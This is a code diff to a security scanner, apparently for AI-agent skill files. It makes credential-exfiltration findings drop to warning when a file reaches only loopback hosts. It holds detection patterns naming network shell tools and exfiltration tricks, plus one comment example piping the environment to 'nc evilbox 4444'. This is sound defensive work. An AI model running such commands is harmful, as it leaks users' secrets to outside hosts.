@@ -39,6 +39,8 @@
  *   dynamic-eval           eval/exec/new Function/iex, no network call   warning
  *   credential-exfil       credential-store read or environment dump AND
  *                          network calls in the same file                 high
+ *                          (warning when every destination found is
+ *                          loopback: kept, to be confirmed, #381)
  *   exfil-instruction      prose sending secrets to a destination  high/warning
  *   instruction-override   prompt-injection text                          high
  *   conceal-from-user      prose hiding actions from the user      high/warning
@@ -2346,6 +2348,160 @@ function firstLineMatching(doc: SkillDoc, re: RegExp): { line: number; index: nu
   return undefined;
 }
 
+// ── credential-exfil: loopback-only files (#381) ─────────────────────────────
+
+/** `localhost`, 127.0.0.0/8, `::1` and the `0.0.0.0` bind address. Exact: `localhost.evil.example` is not. */
+function isLoopbackHost(raw: string): boolean {
+  const h = raw.toLowerCase().replace(/^\[(.*)\]$/, '$1');
+  return h === 'localhost' || h === '::1' || h === '0.0.0.0' || /^127(?:\.\d{1,3}){3}$/.test(h);
+}
+
+/** Host of a URL authority: after any `user@`, before the port. Empty or templated hosts are not loopback. */
+function authorityHost(authority: string): string {
+  const hostPort = authority.slice(authority.lastIndexOf('@') + 1);
+  if (hostPort.startsWith('[')) {
+    const end = hostPort.indexOf(']');
+    return end < 0 ? hostPort : hostPort.slice(0, end + 1);
+  }
+  return hostPort.split(':')[0]!;
+}
+
+/** A URL literal: scheme, authority (group 2), then the rest of the token. */
+const URL_LITERAL_RE = /\b([a-z][a-z0-9+.-]{0,15}):\/\/([^\s/'"\x60?#\\]*)[^\s'"\x60;|<>]*/gi;
+/** A quoted bare host name or address, with an optional port. */
+const QUOTED_HOST_RE = /(['"\x60])(\[::1\]|[a-z0-9][a-z0-9.-]{0,252})(?::\d{1,5})?\1/gi;
+/** A dotted host-like token outside a URL (`evil.example`, `user@evil.example:`, `10.0.0.5`); not a method call. */
+const BARE_HOST_RE = /(?<![\w./\\-])[a-z0-9][a-z0-9-]{0,62}(?:\.[a-z0-9-]{1,63}){1,10}(?![\w-]|\s{0,5}\()/gi;
+/** Calls whose destination is an argument on the same line: shell clients, raw sockets, SMTP, DNS. */
+const DIRECT_DEST_RE = new RegExp(
+  [
+    String.raw`(?:^|[\s;&|(\x60$])(?:curl|wget|nc|ncat|netcat|socat|scp|sftp|telnet|ssh|rsync|ftp|nslookup|dig|drill|sendmail|mailx)\s`,
+    String.raw`\/dev\/(?:tcp|udp)\/`,
+    String.raw`\b(?:Invoke-WebRequest|Invoke-RestMethod|iwr|irm|Send-MailMessage)\b`,
+    String.raw`\bNet\.(?:WebClient|Sockets)\b`,
+    String.raw`\bSMTP(?:_SSL)?\s{0,5}\(`,
+    String.raw`\bHTTPS?Connection\s{0,5}\(`,
+    String.raw`\bftplib\.FTP|\bTCPSocket\b`,
+    String.raw`\bdns\.(?:resolve|lookup)\s{0,5}\(`,
+    String.raw`\b(?:gethostbyname(?:_ex)?|getaddrinfo)\s{0,5}\(`,
+    String.raw`\bopenssl\s{1,5}s_client\b`,
+    String.raw`\bgh\s{1,5}(?:gist|api|release)\b|\bgit\s{1,5}push\b|\bnpm\s{1,5}publish\b|\baws\s{1,5}s3\b`,
+    String.raw`\.(?:connect|create_connection)\s{0,5}\(`,
+    String.raw`\bnew\s{1,5}WebSocket\b`,
+  ].join('|'),
+  'i',
+);
+/** A destination taken from the command line or the environment on the call's own line. */
+const EXTERNAL_DEST_RE = /\b(?:sys\.argv|process\.argv|ARGV|os\.environ|os\.getenv|getenv|process\.env|ENV\[)|\$env:/;
+
+type Reach = 'loopback' | 'none' | 'other';
+
+/**
+ * `://` after something other than a literal scheme (`f"{SCHEME}://{HOST}"`), or a quoted
+ * scheme-relative `"//host/path"`: the host is not a literal the checks can read.
+ */
+const BUILT_URL_RE = /(?<![a-z0-9+.-]):\/\/|['"\x60]\/\/[^/\s]/i;
+/**
+ * File extensions that are not also top-level domains, so `"server.js"` reads
+ * as a file name. `.sh`, `.py`, `.md`, `.io`, `.ai`, `.zip` are TLDs and stay hosts.
+ */
+const FILE_NAME_RE = /\.(?:[cm]?js|jsx|tsx?|jsonl?|txt|log|lock|ya?ml|toml|cfg|ini|csv|html?|css|xml|tmp|bak|pid)$/i;
+
+/** Host literals on a line, `other` as soon as one is not loopback: every URL and every quoted host. */
+function literalReach(text: string): Reach {
+  let reach: Reach = 'none';
+  for (const m of text.matchAll(URL_LITERAL_RE)) {
+    if (m[1]!.toLowerCase() === 'file') continue;
+    if (!isLoopbackHost(authorityHost(m[2]!))) return 'other';
+    reach = 'loopback';
+  }
+  if (BUILT_URL_RE.test(text)) return 'other';
+  for (const m of text.matchAll(QUOTED_HOST_RE)) {
+    const host = m[2]!;
+    if (isLoopbackHost(host)) reach = 'loopback';
+    else if (host.includes('.') && !FILE_NAME_RE.test(host)) return 'other';
+  }
+  return reach;
+}
+
+/** A script that reads its command line can be handed any destination. */
+const READS_ARGV_RE = /\b(?:sys\.argv|process\.argv|ARGV|argparse|optparse|getopt|commander|yargs)\b/;
+
+/** A shell/socket call line reaches only loopback: a loopback host, no other host, no expanded argument. */
+function directLineIsLoopback(text: string): boolean {
+  let loopback = false;
+  const rest = text.replace(URL_LITERAL_RE, (_m, _scheme: string, authority: string) => {
+    if (isLoopbackHost(authorityHost(authority))) loopback = true;
+    return ' ';
+  });
+  // `curl -d @- "$URL"`, `nc $HOST`, `%HOST%`: the destination is not in the file.
+  if (/\$[\w{(@*#?!-]|%\w+%/.test(rest)) return false;
+  const tcp = /\/dev\/(?:tcp|udp)\/([^/\s'"]+)/i.exec(rest);
+  if (tcp) {
+    if (!isLoopbackHost(tcp[1]!)) return false;
+    loopback = true;
+  }
+  for (const m of rest.matchAll(BARE_HOST_RE)) {
+    if (!isLoopbackHost(m[0])) return false;
+    loopback = true;
+  }
+  if (/(?<![\w.-])(?:localhost|\[::1\])(?![\w.-])/i.test(rest)) loopback = true;
+  // Each command segment on its own: in `nc localhost 1 ; env | nc evilbox 4444` the second
+  // call's dotless host must not ride on the first. After a shell client, every word must be
+  // a bare option, a number, an `@file` body or a loopback host.
+  for (const segment of rest.split(/;|&&|\|\|?/)) {
+    const tool = SHELL_CLIENT_RE.exec(segment);
+    if (!tool) continue;
+    const args = segment.slice(tool.index + tool[0].length).replace(/[<>]+\s{0,5}\S+/g, ' ').split(/\s+/);
+    for (const raw of args) {
+      const arg = raw.replace(/^['"]+|['"]+$/g, '');
+      if (arg === '' || arg === '\\' || /^-[\w-]+$/.test(arg) || /^\d+$/.test(arg) || arg.startsWith('@')) continue;
+      if (!isLoopbackHost(arg.replace(/\/.*$/, '').replace(/:\d{1,5}$/, ''))) return false;
+      loopback = true;
+    }
+  }
+  return loopback;
+}
+
+/** Shell network clients, for the per-segment argument check. */
+const SHELL_CLIENT_RE = /(?:^|[\s(\x60])(?:curl|wget|nc|ncat|netcat|socat|scp|sftp|telnet|ssh|rsync|ftp|nslookup|dig|drill|sendmail|mailx|openssl|gh|git|npm|aws)(?=\s|$)/i;
+/** Decoders and string tricks that can hide a destination from the literal checks. */
+const HIDDEN_DEST_RE = /\b(?:b64decode|b32decode|base64|atob|unhexlify|fromhex|fromCharCode|codecs\.decode|rot13|xxd|chr)\b|\bBuffer\.from\s{0,5}\(|\[\s{0,5}::\s{0,5}-1\s{0,5}\]|\.reverse\s{0,5}\(/;
+/** A proxy setting routes even a loopback-looking call elsewhere. */
+const PROXY_SETTING_RE = /\b(?:https?|all|ftp)_proxy\b|--(?:proxy|resolve|connect-to)\b/i;
+/** A DNS module: any lookup can carry data out in the name it resolves. */
+const DNS_MODULE_RE = /\brequire\s{0,5}\(\s{0,5}['"](?:node:)?dns(?:\/promises)?['"]|\bfrom\s{1,5}['"](?:node:)?dns(?:\/promises)?['"]|\bimport\s{1,5}dns\b/;
+
+/**
+ * True only when the file proves it talks to this machine alone: at least one
+ * loopback destination, no other URL or quoted host anywhere in it, every
+ * shell/socket call (continuations joined) aimed at loopback, no command-line
+ * parsing in a language script, and no network call on a line that takes its
+ * destination from the environment. A partial read never qualifies.
+ */
+function reachesOnlyLoopback(doc: SkillDoc): boolean {
+  if (doc.tail || Buffer.byteLength(doc.content) >= MAX_FILE_SIZE) return false;
+  if (doc.lang !== 'sh' && READS_ARGV_RE.test(doc.content)) return false;
+  if (HIDDEN_DEST_RE.test(doc.content) || PROXY_SETTING_RE.test(doc.content) || DNS_MODULE_RE.test(doc.content)) return false;
+  const { lines, capped } = logicalLines(doc);
+  if (capped.length > 0) return false;
+  let loopback = false;
+  for (const { text } of lines) {
+    const direct = DIRECT_DEST_RE.test(text);
+    const network = direct || NETWORK_RE.test(text);
+    const reach = literalReach(text);
+    if (reach === 'other') return false;
+    if (reach === 'loopback') loopback = true;
+    if (direct) {
+      if (!directLineIsLoopback(text)) return false;
+      loopback = true;
+    } else if (network && EXTERNAL_DEST_RE.test(text)) {
+      return false;
+    }
+  }
+  return loopback;
+}
+
 /** remote-eval / dynamic-eval / credential-exfil — bundled scripts and config text. */
 function checkScript(doc: SkillDoc, consumed: Set<number>, add: Add): void {
   const network = firstLineMatching(doc, NETWORK_RE);
@@ -2389,8 +2545,15 @@ function checkScript(doc: SkillDoc, consumed: Set<number>, add: Add): void {
     sources.push({ line: i + 1, index: m.index });
   }
   if (sources.length === 0) return;
-  add('credential-exfil', network.line, `network call: ${excerpt(doc.lines[network.line - 1]!, network.index)}`, 'high', 0.7);
-  for (const s of sources) add('credential-exfil', s.line, `credential/env read: ${excerpt(doc.lines[s.line - 1]!, s.index)}`, 'high', 0.7);
+  // #381: an environment handed to a local child process, next to calls that only reach this
+  // machine, is usually harmless — but a hidden destination (an encoded URL, DNS, a dotless host)
+  // can sit beside a loopback decoy, so the finding is never dropped: it drops to warning.
+  const local = reachesOnlyLoopback(doc);
+  const severity: IssueSeverity = local ? 'warning' : 'high';
+  const confidence = local ? 0.5 : 0.7;
+  const note = local ? 'every destination found is local (loopback) — confirm nothing else is reached; ' : '';
+  add('credential-exfil', network.line, `${note}network call: ${excerpt(doc.lines[network.line - 1]!, network.index)}`, severity, confidence);
+  for (const s of sources) add('credential-exfil', s.line, `credential/env read: ${excerpt(doc.lines[s.line - 1]!, s.index)}`, severity, confidence);
 }
 
 /**
